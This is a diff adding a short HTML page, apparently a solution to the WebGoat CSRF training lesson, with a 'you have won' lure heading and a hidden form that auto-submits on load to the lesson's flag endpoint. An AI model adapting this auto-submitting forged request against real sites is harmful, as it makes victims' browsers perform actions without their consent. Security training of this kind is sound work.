@@ -1,0 +1,16 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+</head>
+<body>
+  <h1>Herzlichen Glückwunsch! Sie haben gewonnen!</h1>
+
+  <form id="csrfForm" action="http://3.238.41.26:8080/WebGoat/csrf/basic-get-flag">
+    <input type="hidden" name="tom" value="2342384">
+  </form>
+  <script>
+    document.getElementById("csrfForm").submit();
+  </script>
+</body>
+</html>
